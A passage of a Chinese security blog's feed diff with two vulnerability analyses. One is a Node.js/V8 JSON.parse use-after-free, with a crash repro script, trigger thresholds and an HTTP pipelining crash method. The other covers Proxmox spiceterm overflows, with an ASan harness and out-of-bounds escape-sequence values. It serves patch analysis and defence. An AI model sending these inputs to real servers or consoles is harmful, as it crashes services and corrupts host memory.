+<figure class="highlight cpp"><table><tr><td class="code"><pre><span class="line"><span class="comment">// deps/v8/src/api/api.h</span></span><br><span class="line"><span class="keyword">const</span> <span class="keyword">int</span> kHandleBlockSize = i::KB - <span class="number">2</span>;   <span class="comment">// 1022 个 slot，共 8176 B</span></span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">void</span> <span class="title">HandleScopeImplementer::DeleteExtensions</span><span class="params">(internal::Address* prev_limit)</span> </span>&#123;</span><br><span class="line">  <span class="keyword">while</span> (!blocks_.empty()) &#123;</span><br><span class="line">    internal::Address* block_start = blocks_.back();</span><br><span class="line">    internal::Address* block_limit = block_start + kHandleBlockSize;</span><br><span class="line">    <span class="keyword">if</span> (block_start &lt; prev_limit &amp;&amp; prev_limit &lt;= block_limit) <span class="keyword">break</span>;  <span class="comment">// 命中「仍在用」</span></span><br><span class="line">    blocks_.pop_back();</span><br><span class="line">    <span class="keyword">if</span> (spare_ != <span class="literal">nullptr</span>) DeleteArray(spare_);</span><br><span class="line">    spare_ = block_start;                    <span class="comment">// 最后一个块留作 spare_</span></span><br><span class="line">  &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>正序关的时候， <code>prev_limit</code>  和  <code>blocks_</code>  里的块对不上号，这个循环会一路 pop 到  <code>blocks_</code>  为空：所有扩展 block 被清掉，只留一个当成  <code>spare_</code> ，而最外层 scope 还踩在「第一块」上。紧接着同一轮里的下一次 handle 分配顶到 block 边界 →  <code>HandleScope::Extend()</code>  发现  <code>blocks_-&gt;empty()</code>  → 把  <code>spare_</code>  拿回来从 <strong>slot 0</strong> 重新发，覆盖掉仍在使用的 handle。公告里用到的那个崩溃细节就是这么来的：第二发  <code>[16705,</code>  嵌套超过 1022 层后，新 handle 撞上了解析器持有的  <code>object_constructor_</code>  handle，数  <code>16705</code>  被当成了函数指针。</p>
+<p><img data-src="/uploads/2026/12/1797983114502-7b82c-fig1_mechanism.png?v=2" alt="图1：根因与 HandleScope 生命周期示意" /></p>
+<p>补丁之后  <code>JsonContinuations</code>  的析构函数会  <code>while (!stack_.empty()) Pop();</code> ，保证每条早退路径都是 LIFO 关闭。同一份 payload 在 26.15.1 上 5 项全活。</p>
+<h2 id="三-自建靶场最小复现与三组阈值"><a class="anchor" href="#三-自建靶场最小复现与三组阈值">#</a> 三、自建靶场：最小复现与三组阈值</h2>
+<p>环境只用官方二进制和本机回环： <code>node-v26.15.0-linux-x64</code> （V8 14.6.202.34-node.58）与  <code>node-v26.15.1-linux-x64</code> （V8 14.6.202.34-node.59）。下面这份 20 行的 JS 是我自己写的最小复现，不依赖任何公开 PoC—— 它甚至没有 HTTP，只演示「早退损坏 + 同轮二次解析」两个动作：</p>
+<figure class="highlight js"><table><tr><td class="code"><pre><span class="line"><span class="comment">// repro.js — node repro.js &lt;mode&gt; &lt;d1&gt; &lt;d2&gt;</span></span><br><span class="line"><span class="keyword">const</span> mode = process.argv[<span class="number">2</span>] || <span class="string">&quot;plain&quot;</span>;</span><br><span class="line"><span class="keyword">const</span> d1 = <span class="built_in">parseInt</span>(process.argv[<span class="number">3</span>] || <span class="string">&quot;8000&quot;</span>, <span class="number">10</span>);</span><br><span class="line"><span class="keyword">const</span> d2 = <span class="built_in">parseInt</span>(process.argv[<span class="number">4</span>] || <span class="string">&quot;1200&quot;</span>, <span class="number">10</span>);</span><br><span class="line"><span class="keyword">const</span> rev = mode === <span class="string">&quot;reviver3&quot;</span> ? <span class="function">(<span class="params">k, v, ctx</span>) =&gt;</span> v : <span class="literal">undefined</span>;</span><br><span class="line"></span><br><span class="line"><span class="comment">// 第一发：&#x27;[1,&#x27; 重复 d1 次再给个 1 → 最内层数组在 Expect&lt;RBRACK&gt; 遇到 EOS 早退</span></span><br><span class="line"><span class="keyword">const</span> p1 = <span class="string">&quot;[1,&quot;</span>.repeat(d1) + <span class="string">&quot;1&quot;</span>;</span><br><span class="line"><span class="keyword">try</span> &#123; rev ? <span class="built_in">JSON</span>.parse(p1, rev) : <span class="built_in">JSON</span>.parse(p1); &#125; <span class="keyword">catch</span> (e) &#123; <span class="comment">/* catch 救不了 */</span> &#125;</span><br><span class="line"></span><br><span class="line"><span class="comment">// 第二发：同一轮事件循环里把 handle 推向 Extend()</span></span><br><span class="line"><span class="keyword">const</span> p2 = <span class="string">&quot;[16705,&quot;</span>.repeat(d2) + <span class="string">&quot;&#123;&#125;&quot;</span> + <span class="string">&quot;]&quot;</span>.repeat(d2);</span><br><span class="line"><span class="built_in">JSON</span>.parse(p2);</span><br><span class="line"><span class="built_in">console</span>.log(<span class="string">&quot;SURVIVED&quot;</span>);</span><br></pre></td></tr></table></figure>
+<p>跑起来是这样：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">$ node-v26.15.0-linux-x64/bin/node repro.js plain 8000 1200</span><br><span class="line">Segmentation fault (core dumped)</span><br><span class="line">$ <span class="built_in">echo</span> $?</span><br><span class="line">139</span><br><span class="line">$ node-v26.15.1-linux-x64/bin/node repro.js plain 8000 1200</span><br><span class="line">SURVIVED</span><br><span class="line">$ <span class="built_in">echo</span> $?</span><br><span class="line">0</span><br></pre></td></tr></table></figure>
+<p><strong>阈值一：d2（第二发深度）= 1022，正好是  <code>kHandleBlockSize</code> 。</strong> 固定 d1=8000，把 d2 二分：1021 存活、1022 开始 SIGSEGV（复跑 3 次结果一致）。多一层就多一个 handle slot，1022 个 slot 填满一个 block， <code>Extend()</code>  才会去动  <code>spare_</code> 。这个数字和源码里的常量对得上，不是巧合。</p>
+<p><strong>阈值二：d1（第一发深度）随  <code>--stack-size</code>  线性移动。</strong> 无 reviver 的  <code>JSON.parse</code>  先走递归解析器，要等  <code>StackLimitCheck</code>  报栈溢出才切到迭代版。默认 984 KB 栈下二分到 7144 存活 / 7145 崩；把 V8 的栈调小，门槛立刻塌下来：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">--stack-size    触发阈值（&#x27;[1,&#x27;×N + &#x27;1&#x27;，d2=1200）    请求体大小</span><br><span class="line">200 KB          2035                                   6.1 KB</span><br><span class="line">400 KB          3057</span><br><span class="line">600 KB          5101</span><br><span class="line">800 KB          6123</span><br><span class="line">984 KB（默认）  7145                                   21.4 KB</span><br><span class="line">1400 KB         10211</span><br></pre></td></tr></table></figure>
+<p>相邻档的差值是 1022 的整数倍（+1022 / +2044 / +1022 / +1022 / +3066），说明「递归上限 + 一个 handle block 的 1022 层」这个模型是对的。</p>
+<p><img data-src="/uploads/2026/12/1797983132624-lapfb-fig2_stacksize.png?v=2" alt="图2：--stack-size 与触发深度曲线" /></p>
+<p><strong>阈值三：6 个早退点 5/5 崩，两条安全路径 0/5 崩。</strong> 用  <code>'[1,'×8000</code>  做前缀把内层片段送到迭代解析器，逐个试 6 个  <code>EXPECT_RETURN_ON_ERROR</code>  位置，再拿「值位置遇到  <code>]</code> /EOS」这两条写了显式  <code>while</code>  清理的路径当对照组：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">26.15.0 上用 &#x27;[1,&#x27;×8000 + 片段，catch 后紧跟 &#x27;[16705,&#x27;×1200+&#x27;&#123;&#125;&#x27;   (每格 5 次)</span><br><span class="line">A &#123;1:2&#125;              → Expect&lt;STRING&gt;            5/5 SIGSEGV</span><br><span class="line">B &#123;&quot;a&quot; 1&#125;            → Expect&lt;COLON&gt;             5/5 SIGSEGV</span><br><span class="line">C &#123;&quot;a&quot;:1,2:3&#125;        → comma 后 Expect&lt;STRING&gt;   5/5 SIGSEGV</span><br><span class="line">D &#123;&quot;a&quot;:1,&quot;b&quot; 2&#125;      → 键后 Expect&lt;COLON&gt;        5/5 SIGSEGV</span><br><span class="line">E &#123;&quot;a&quot;:1 &quot;b&quot;:2&#125;      → BuildJsonObject 后 Expect&lt;RBRACE&gt;  5/5</span><br><span class="line">F [1 2]              → BuildJsonArray 后 Expect&lt;RBRACK&gt;   5/5</span><br><span class="line">I &#x27;[1,&#x27;×N + &#x27;1&#x27;      → Expect&lt;RBRACK&gt; 遇 EOS     5/5</span><br><span class="line">G [1,]               → 值位置遇 RBRACK（显式清理） 0/5 存活</span><br><span class="line">H &#123;&quot;a&quot;:              → 值位置遇 EOS  （显式清理） 0/5 存活</span><br><span class="line">26.15.1 &#123;1:2&#125; / [1 2] / EOS 三种错法                 0/3 存活</span><br></pre></td></tr></table></figure>
+<p><img data-src="/uploads/2026/12/1797983153134-4twzg-fig3_matrix.png?v=2" alt="图3：6 个早退点与 handle 计数矩阵" /></p>
+<p>这里还有个容易踩的坑：<strong>不是所有「深层畸形 JSON」都行。</strong> 纯  <code>[</code>  嵌套到 15000 层（最内层  <code>[1 2]</code> ）根本不崩 —— 因为每层没留下 handle， <code>prev_next</code>  全相等，正序反序都一样。真正累计的是「<strong>这一层有没有分配到一个新的 handle slot</strong>」。</p>
+<h2 id="四-公开分析里没讲的四条"><a class="anchor" href="#四-公开分析里没讲的四条">#</a> 四、公开分析里没讲的四条</h2>
+<p><strong>1）每层必须真分到 handle 才计数。</strong> 用 3 参 reviver 走迭代解析器，量同一套结构的阈值： <code>'[1,'×N+'1'</code>  是 979 存活 / 980 崩（起跑线已占用 42 个 slot，1022−42=980）。在它前面加 500 层或 2000 层  <code>'[true,'</code> ，阈值还是 980，一层都没算；换成 500 层  <code>'[1,'</code> ，阈值正好掉到 480。再横向比一下 8000 层的各种元素： <code>[1,</code> 、 <code>[0,</code> 、 <code>[1.5,</code> 、 <code>[&#123;&#125; ,</code> 、 <code>[[] ,</code> 、 <code>[&quot;abcdefgh&quot;,</code>  全部 5/5 崩； <code>[true,</code> 、 <code>[null,</code> 、 <code>[&quot;a&quot;,</code>  全存活。原因也简单： <code>true</code> / <code>null</code>  直接拿到只读 root handle，单字符 string 命中 V8 的单字符缓存，它们都不新开 slot，所以这些层对「关反顺序」没有贡献。</p>
+<p><strong>2）reviver 的参数个数会拉开三倍阈值，而且 2 参 reviver「冷一次」。</strong> 源码里  <code>collect_source_strings = IsCallable(*reviver)</code> ，只有 3 参 reviver 会一直走 source tracking 的迭代解析器。实测  <code>function rv(k,v,ctx)&#123;return v&#125;</code> ：<strong>1010 层存活、1011 层 SIGSEGV</strong>（ <code>[1 2]</code>  错法），阈值跟在 4 位数的默认栈门槛 7145 完全不是一个量级。换成 2 参  <code>function rv2(k,v)&#123;return v&#125;</code> ：冷态 1500 层照样 139；但把这个函数先拿去做一次小  <code>JSON.parse(&quot;[1]&quot;, rv2)</code>  预热之后，同样的 1500 层 payload 就活了。原因在  <code>json-parser.cc</code>  末尾那几行：V8 优化器给 SFI 打上形参个数信息后， <code>CanOnlyAccessFixedFormalParameters() &amp;&amp; internal_formal_parameter_count_without_receiver() &lt; 3</code>  成立， <code>collect_source_strings</code>  被置回  <code>false</code> ，于是又退回递归解析器。换句话说，公共文章里用 3 参 reviver 测出来的「600 层就崩」，是最坏情况的阈值；只写 2 个参数的线上 reviver 在第一次调用之后就不再走那条路径。</p>
+<p><strong>3）扫描层的报错也会折回早退路径。</strong> 除了 6 个显式  <code>Expect</code>  位置， <code>[1,</code> ×8000 后面接  <code>&quot;\q&quot;</code> 、 <code>01</code> 、 <code>1e</code> 、 <code>tru</code> 、半个字符串这类「先在扫描器里报错」的输入同样 5/5 崩 —— 扫描器报错后 cursor 被拨到末尾，接下来  <code>Expect&lt;RBRACK&gt;</code>  撞上 EOS，一样走到那个  <code>return</code> 。反过来，值位置遇到  <code>]</code> / <code>&#125;</code> / <code>:</code> / <code>,</code>  这四种会走显式  <code>while</code>  清理的路径，才是真的安全。</p>
+<p><strong>4）版本矩阵的边界。</strong>  <code>v25.9.0</code> （V8 14.1）5 次全活； <code>v26.0.0</code> （V8 14.6.202.33-node.19）同 payload 阈值 8167 层才崩、 <code>v26.15.0</code>  是 7145 层，<strong>阈值随 build 变</strong>，所以别拿某个 PoC 的固定深度当通用判据； <code>v26.15.1</code>  全活。27 的 alpha 线公告说 ≤27.0.0-alpha.0.3.0 受影响、0.4.0 修复，本机 glibc 太老（缺  <code>GLIBCXX_3.4.29</code> ）没实测，这条以公告为准。</p>
+<div class="note info">
+<p>把几个数字对一下： <code>kHandleBlockSize = KB - 2 = 1022</code> ；d2 的阈值 1021→1022 正好卡在 1022；3 参 reviver 路径阈值 980 = 1022 − 42； <code>--stack-size</code>  每档差值都是 1022 的整数倍。一套常量能解释全部四组实测，这比任何 PoC 的「20/20」都更让人放心。</p>
+</div>
+<h2 id="五-http-靶场单发-分连接-流水线三组对照"><a class="anchor" href="#五-http-靶场单发-分连接-流水线三组对照">#</a> 五、HTTP 靶场：单发、分连接、流水线三组对照</h2>
+<p>复现包一层最普通的  <code>node:http</code>  echo 服务： <code>req.on('end')</code>  里  <code>JSON.parse(body)</code> ，成功就  <code>JSON.stringify</code>  回 200， <code>catch</code>  里回 400。三组打法的结果差异，比公告里「两个 POST 请求」写得更有意思：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">                         26.15.0                     26.15.1</span><br><span class="line">单发畸形请求              400 Bad Request，进程存活     400，存活</span><br><span class="line">两条独立连接分别发        400 + 200，进程存活           400 + 200，存活</span><br><span class="line">同一连接 HTTP/1.1 流水线  10/10 SIGSEGV，客户端先收到 400  5/5 存活</span><br></pre></td></tr></table></figure>
+<p>原因在 handle scope 的「自愈」窗口：Node 在每个事件循环回调外都套了 scope，损坏状态活不过当前轮次。单发请求时， <code>catch</code>  之后  <code>res.end(...)</code>  走的 handle 分配没顶到  <code>Extend()</code>  的边界；等下一个 tick 的第一个 handle 分配触发  <code>Extend()</code> ， <code>spare_</code>  被重新登记回  <code>blocks_</code> ，记录就「看起来正常」了。我另外把第二发  <code>setTimeout(..., 50)</code>  挪到下一轮再跑，一样存活。要崩，就必须在同一个 socket read 里把两条请求一起塞进去（HTTP/1.1 pipelining），第一发解析失败后，第二发在同一轮里把 handle 推到 1017 层附近触发  <code>Extend()</code> 。这也解释了为什么公告说「nginx 在前面的 RCE 不成立」—— 反代会把请求边界和时序打散，但进程照样可以被单发打崩。</p>
+<p><img data-src="/uploads/2026/12/1797983171158-gh9he-fig4_timeline.png?v=2" alt="图4：同一轮事件循环内才会点爆的时间窗口" /></p>
+<div class="note warning">
+<p><code>try &#123; JSON.parse(req.body) &#125; catch (e) &#123; res.status(400).end() &#125;</code>  不是缓解措施。 <code>SyntaxError</code>  抛出之前，HandleScope 链已经坏了； <code>catch</code>  只能恢复 JS 控制流，恢复不了 C++ 层的 handle 指针和 block 列表。唯一有效的处置是升级到 26.15.1（或 27.0.0-alpha.0.4.0）并重启所有 26.x 进程与容器。</p>
+</div>
+<h2 id="六-自查与处置"><a class="anchor" href="#六-自查与处置">#</a> 六、自查与处置</h2>
+<p>先看版本，再决定要不要连夜发版：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">$ node -v</span><br><span class="line">v26.15.0            <span class="comment"># &lt; 26.15.1 的 26.x 都在影响面内</span></span><br><span class="line">$ node -p <span class="string">&quot;process.versions.v8&quot;</span></span><br><span class="line">14.6.202.34-node.58  <span class="comment"># 修复版是 node.59</span></span><br></pre></td></tr></table></figure>
+<p>三个容易被忽略的点：容器里常把栈调小（ <code>--stack-size</code>  或 ulimit），这会把无 reviver 的普通  <code>JSON.parse</code>  的门槛从 7145 层拉到 2000 层、请求体只要 6 KB；带了 3 参 reviver 的接口阈值更是只有 1011 层；只回  <code>404/400</code>  的接口也可能因为「同轮后续 handle 工作」而崩 —— 别把「没回显」当安全。最后再放一遍判断树：值是  <code>true/null/单字符字符串</code>  的嵌套层不计数，是数字、长字符串、 <code>[]</code> 、 <code>&#123;&#125;</code>  的层每层 1 个 handle slot；满 1022 个 slot 的 block 边界就要看  <code>spare_</code>  被谁拿走了。</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>漏洞分析</tag>
+        <tag>CVE-2026-143945</tag>
+        <tag>Node.js</tag>
+        <tag>V8</tag>
+        <tag>UAF</tag>
       </tags>
   </entry>
   <entry>
@@ -213,6 +362,652 @@
         <tag>免杀对抗</tag>
         <tag>环境密钥</tag>
         <tag>恶意代码分析</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>把 34 GiB 的界面塞进 2 MiB：Proxmox spiceterm/vncterm 五连洞补丁逆推与 ASan 实测（CVE-2026-157312 系列）</title>
+    <url>/2026/12/22/proxmox-console-spiceterm-int-wrap-cve-2026-157312-asan/</url>
+    <content><![CDATA[<h2 id="从一个-2-mib-的-calloc-说起"><a class="anchor" href="#从一个-2-mib-的-calloc-说起">#</a> 从一个 2 MiB 的 calloc 说起</h2>
+<p>12 月 22 日 Proxmox 发布 PSA-2026-00144-1，spiceterm 3.4.3、vncterm 1.9.3 一次修掉 5 个 CVE：CVE-2026-157310（vncterm CSI 越界写）、CVE-2026-157311（spiceterm CSI 越界写）、CVE-2026-157312（spiceterm 整型溢出，9.9）、CVE-2026-157313（spiceterm 剪贴板堆越界读）、CVE-2026-157866（vncterm 内嵌 LibVNCServer 的 Tight 编码器堆溢出）。发现者 John JEAN（Wargan），修复 Fabian Grünbichler。</p>
+<a id="more"></a>
+<p>这两个程序是 PVE 里点「Console」时被拉起来的终端模拟器，跑在宿主机上、<strong>以 root 身份</strong>，每个控制台会话一个进程。所谓 guest→host 隔离，在它们这一层就是一条 pty：容器里  <code>cat</code>  出来的字节、虚拟机串口吐出来的字节，都会原样喂进宿主机 root 进程的转义序列解析器。SPICE 那条路更直接，客户端发来的 agent 消息（剪贴板、显示器尺寸）也落在同一个进程里。</p>
+<p>:::note info 一句话版<br />
+五个 CVE 里最容易复现的两条都出自同一个  <code>int</code> ： <code>spiceterm_resize()</code>  的  <code>width * total_height</code>  截成 32 位之后只剩 1/16384， <code>ESC[nP/@/S</code>  的参数则能把偏移打到 cells 前后 ±2 GiB。3.4.3 把 9 个补丁一次打完，但新加的  <code>msg_pending</code>  状态机有一个 4 GiB 的坑，粘大段文本也被顺手限制到了 2028 字节。<br />
+:::</p>
+<p>这次补丁系列一共 9 个提交，改动量不大，但味道很密：一个 32 位乘法、一个无上限的 CSI 参数、一个 off-by-one、一个「先乘后检查」。我把 3.4.2 和 3.4.3 两棵树都拉下来，用 spiceterm 自己的  <code>spiceterm.c</code>  编了个不接 SPICE 的 harness，ASan + UBSan 实测了每一条。下面把补丁、复现、以及两个公开分析里没写的副作用一起摆出来。</p>
+<table>
+<thead>
+<tr>
+<th>提交 (spiceterm)</th>
+<th>一句话</th>
+<th>对应</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>4b24206</code></td>
+<td>CSI 参数计数 ≤16、数值饱和到 0xffff</td>
+<td>CVE-2026-157311</td>
+</tr>
+<tr>
+<td><code>aaf958b</code></td>
+<td>ICH ( <code>ESC[n@</code> ) off-by-one 写 8 字节</td>
+<td>同系列</td>
+</tr>
+<tr>
+<td><code>cd1c5ca</code></td>
+<td>滚动范围检查  <code>top + lines</code>  溢出</td>
+<td>同系列</td>
+</tr>
+<tr>
+<td><code>1a4035c</code></td>
+<td>resize 尺寸 clamp 到 2560×1440</td>
+<td>CVE-2026-157312</td>
+</tr>
+<tr>
+<td><code>cc5bd41</code></td>
+<td>pty 读取失败后不再拿  <code>len=-1</code>  去解析</td>
+<td>pty 健壮性</td>
+</tr>
+<tr>
+<td><code>049834f</code></td>
+<td>vdagent 分块 / 消息长度校验</td>
+<td>CVE-2026-157313</td>
+</tr>
+<tr>
+<td><code>1f060f5</code>  /  <code>86efbea</code>  /  <code>c255b47</code></td>
+<td>剪贴板、光标、环形缓冲区的内存错误</td>
+<td>同系列</td>
+</tr>
+</tbody>
+</table>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797979979891-16cge-fig1_attack_surface.png?v=2" alt="spiceterm 两条不可信输入路径与 7 个补丁的落点" /></p>
+<h2 id="把-342-343-编成-asan-harness"><a class="anchor" href="#把-342-343-编成-asan-harness">#</a> 把 3.4.2 / 3.4.3 编成 ASan harness</h2>
+<p>仓库本身很好编，依赖就三个。关键是别去接真正的 SPICE server： <code>spiceterm_putchar()</code> 、 <code>init_spiceterm()</code>  这些都在  <code>spiceterm.c</code>  里，只要把  <code>screen.c</code>  的几个绘制回调打成空函数，就能拿到一个纯粹的「字节进、内存错误出」的驱动程序。</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">apt-get install -y --no-install-recommends libspice-server-dev \</span><br><span class="line">    libspice-protocol-dev libglib2.0-dev pkg-config</span><br><span class="line">git <span class="built_in">clone</span> https://git.proxmox.com/git/spiceterm.git</span><br><span class="line"><span class="built_in">cd</span> spiceterm &amp;&amp; git worktree add ../spiceterm-vuln 4b24206^   <span class="comment"># 3.4.2 基线 ed0cf40</span></span><br><span class="line"><span class="built_in">cd</span> ../spiceterm-vuln/src</span><br><span class="line">gcc -fsanitize=address,undefined -fno-omit-frame-pointer -g -O1 \</span><br><span class="line">    $(pkg-config --cflags glib-2.0 spice-protocol spice-server) \</span><br><span class="line">    ../../harness.c input.c event_loop.c auth-pve.c -o h_vuln \</span><br><span class="line">    -lutil $(pkg-config --libs glib-2.0 spice-protocol spice-server)</span><br></pre></td></tr></table></figure>
+<p>harness 的骨架很短，就是  <code>init_spiceterm(vt, 744, 400)</code>  之后逐字节喂  <code>spiceterm_putchar()</code> ：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="meta">#<span class="meta-keyword">define</span> main spiceterm_main</span></span><br><span class="line"><span class="meta">#<span class="meta-keyword">include</span> <span class="meta-string">&quot;spiceterm.c&quot;</span></span></span><br><span class="line"><span class="meta">#<span class="meta-keyword">undef</span> main</span></span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">static</span> spiceTerm *<span class="title">mkterm</span><span class="params">(<span class="keyword">uint32_t</span> w, <span class="keyword">uint32_t</span> h)</span> </span>&#123;</span><br><span class="line">    spiceTerm *vt = g_malloc0(<span class="keyword">sizeof</span>(spiceTerm));</span><br><span class="line">    SpiceScreen *scr = g_malloc0(<span class="keyword">sizeof</span>(SpiceScreen));   <span class="comment">// 假 screen，只喂尺寸</span></span><br><span class="line">    vt-&gt;screen = scr; vt-&gt;utf8 = <span class="number">1</span>;</span><br><span class="line">    init_spiceterm(vt, w, h);                            <span class="comment">// 744x400 -&gt; 93 列 x 25 行</span></span><br><span class="line">    <span class="keyword">return</span> vt;</span><br><span class="line">&#125;</span><br><span class="line"><span class="function"><span class="keyword">static</span> <span class="keyword">void</span> <span class="title">feed</span><span class="params">(spiceTerm *vt, <span class="keyword">const</span> <span class="keyword">char</span> *s, <span class="keyword">int</span> n)</span> </span>&#123;</span><br><span class="line">    <span class="keyword">for</span> (<span class="keyword">int</span> i = <span class="number">0</span>; i &lt; n; i++) spiceterm_putchar(vt, (<span class="keyword">unsigned</span> <span class="keyword">char</span>)s[i]);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>踩了个小坑：这台机器上有个环境库在  <code>ldd</code>  里排在  <code>libasan.so</code>  前面，ASan 直接拒跑（ <code>ASan runtime does not come first in initial library list</code> ），跑的时候得  <code>LD_PRELOAD=$(gcc -print-file-name=libasan.so)</code> 。默认几何 744×400 换算下来是 93 列 × 25 行， <code>total_height = height * 20 = 500</code> ， <code>cells</code>  一次  <code>calloc</code>  是  <code>93 * 500 * 8 = 372,000</code>  字节 —— 后面所有「多少字节之外」都以这个数字为参照。</p>
+<h2 id="cve-2026-15731232-位的乘法34-gb-的界面"><a class="anchor" href="#cve-2026-15731232-位的乘法34-gb-的界面">#</a> CVE-2026-157312：32 位的乘法，34 GB 的界面</h2>
+<p>补丁  <code>1a4035c</code>  的提交信息写得很直白： <code>spiceterm_resize()</code>  的 width /height 直接来自 SPICE 客户端的  <code>VD_AGENT_MONITORS_CONFIG</code> ， <code>spice_screen_resize()</code>  会把主画面夹到  <code>MAX_WIDTH x MAX_HEIGHT</code> ，但  <code>init_spiceterm()</code>  拿到的是<strong>没夹过</strong>的原值，然后用 int 乘法算 cell 数量：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="comment">// 3.4.2, src/spiceterm.c:1507</span></span><br><span class="line">vt-&gt;cells = (TextCell *)<span class="built_in">calloc</span>(<span class="keyword">sizeof</span>(TextCell), vt-&gt;width * vt-&gt;total_height);</span><br></pre></td></tr></table></figure>
+<p>请求 524288×52432 像素： <code>width/8 = 65536</code>  列， <code>height/16 = 3277</code>  行， <code>total_height = 3277*20 = 65540</code> 。两者相乘  <code>0x100040000</code> ，截成 int32 就是 262,144 个 cell， <code>calloc(8, 262144)</code>  只给了 2,097,152 字节；而几何信息还理直气壮地写着 4,295,229,440 个 cell（34.4 GiB）。UBSan 在 init 的那行乘法和下面的清零循环各报一次：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">spiceterm.c:1507:64: runtime error: signed integer overflow: 65536 * 65540 cannot be represented in type &#x27;int&#x27;</span><br><span class="line">spiceterm.c:1509:31: runtime error: signed integer overflow: 65536 * 65540 cannot be represented in type &#x27;int&#x27;</span><br><span class="line">after resize: width=65536 height=3277 total_height=65540 cellptr=... usable=2097152</span><br></pre></td></tr></table></figure>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797980179763-ej3uf-fig2_resize_wrap.png?v=2" alt="CVE-2026-157312：int32 回绕后的 2 MiB 分配与 34.4 GiB 逻辑几何" /></p>
+<p><code>usable=2097152</code>  是  <code>malloc_usable_size()</code>  实测的分配大小。接下来写第 5 行（ <code>5 * 65536 = 327,680</code>  号 cell，字节偏移 +2.62 MB）就落在分配区外：ASan 版因为 2 MB 大分配被 allocator 留了一圈未投毒的空隙反而没响，普通  <code>-O1</code>  构建直接  <code>Segmentation fault (rc=139)</code> ；把尺寸换成  <code>1048576×65552</code> ，int32 乘积是负数， <code>calloc</code>  返回 NULL，第一个字符就死在  <code>spiceterm_putchar</code>  里（ASan 报  <code>SEGV on unknown address 0x000000100004</code> ）。</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 挑尺寸用的小脚本：int32 回绕后还能「正且小」的组合</span></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">wrap</span>(<span class="params">w, h</span>):</span></span><br><span class="line">    cols, total = w // <span class="number">8</span>, (h // <span class="number">16</span>) * <span class="number">20</span></span><br><span class="line">    i32 = ((cols * total + <span class="number">2</span>**<span class="number">31</span>) % <span class="number">2</span>**<span class="number">32</span>) - <span class="number">2</span>**<span class="number">31</span></span><br><span class="line">    <span class="keyword">return</span> cols, total, cols * total, i32</span><br><span class="line"><span class="keyword">for</span> w, h <span class="keyword">in</span> [(<span class="number">524288</span>, <span class="number">52432</span>), (<span class="number">1048576</span>, <span class="number">26224</span>), (<span class="number">1048576</span>, <span class="number">65552</span>), (<span class="number">2097152</span>, <span class="number">65536</span>)]:</span><br><span class="line">    print(w, h, wrap(w, h))</span><br><span class="line"><span class="comment"># 524288 52432 -&gt; (65536, 65540, 4295229440, 262144)     -&gt; 2.0 MiB</span></span><br><span class="line"><span class="comment"># 1048576 26224 -&gt; (131072, 32780, 4296540160, 1572864)   -&gt; 12.0 MiB</span></span><br><span class="line"><span class="comment"># 1048576 65552 -&gt; (131072, 81940, 10740039680, -2144862208) -&gt; calloc 失败</span></span><br><span class="line"><span class="comment"># 2097152 65536 -&gt; (262144, 81920, 21474836480, 0)        -&gt; calloc(8, 0)</span></span><br></pre></td></tr></table></figure>
+<p>修复就是  <code>CLAMP(width, MIN_WIDTH, MAX_WIDTH)</code>  再按 8/16 对齐，零尺寸单独 return（客户端用 0 表示关闭显示器）。夹完之后最大 2560×1440 → 320 列 × 1800 行 = 576,000 个 cell，离 INT_MAX 差着三个数量级。</p>
+<h2 id="cve-2026-157311一个参数2-gib-的写入半径"><a class="anchor" href="#cve-2026-157311一个参数2-gib-的写入半径">#</a> CVE-2026-157311：一个参数，±2 GiB 的写入半径</h2>
+<p><code>4b24206</code>  修的是 CSI 解析器里的两件事： <code>esc_count</code>  没上限（ <code>esc_buf[16]</code> ，每个  <code>;</code>  加一，消费者还按  <code>esc_count</code>  去遍历），参数值也没上限（ <code>unsigned int</code>  里乘 10 累加，最后由各 handler 赋给  <code>int c</code> ）。修法是把计数卡在 16、数值饱和在  <code>0xffff</code> 。</p>
+<p>先看参数值。 <code>ESC[nP</code> （DCH，删字符）里  <code>c = vt-&gt;esc_buf[0]</code> ，然后  <code>if (c &gt; vt-&gt;width - vt-&gt;cx) c = ...</code>  这个「钳位」对负数是永远不会触发的 —— 负数当然小于  <code>width - cx</code> 。于是  <code>c</code>  保持负数， <code>for (x = vt-&gt;cx; x &lt; vt-&gt;width - c; x++)</code>  循环体里的  <code>src = dst + c</code>  就跑到  <code>cells</code>  前面去了。实测把 93 列终端打满， <code>n</code>  取几个值：</p>
+<table>
+<thead>
+<tr>
+<th><code>ESC[nP</code>  的 n</th>
+<th>int32 c</th>
+<th>ASan 实测</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>4294967295</code>  (0xFFFFFFFF)</td>
+<td>-1</td>
+<td><code>READ of size 8 ... 8 bytes before 372000-byte region</code></td>
+</tr>
+<tr>
+<td><code>4294967294</code></td>
+<td>-2</td>
+<td>16 bytes before</td>
+</tr>
+<tr>
+<td><code>4294967200</code>  (0xFFFFFFA0)</td>
+<td>-96</td>
+<td>768 bytes before</td>
+</tr>
+<tr>
+<td><code>2147483742</code></td>
+<td>-2147483554</td>
+<td><code>width - c == INT_MAX</code> ，2^31 次迭代 → SEGV</td>
+</tr>
+<tr>
+<td><code>2147483741</code></td>
+<td>-2147483555</td>
+<td><code>width - c</code>  自身溢出成负数，循环直接不进（no-op）</td>
+</tr>
+</tbody>
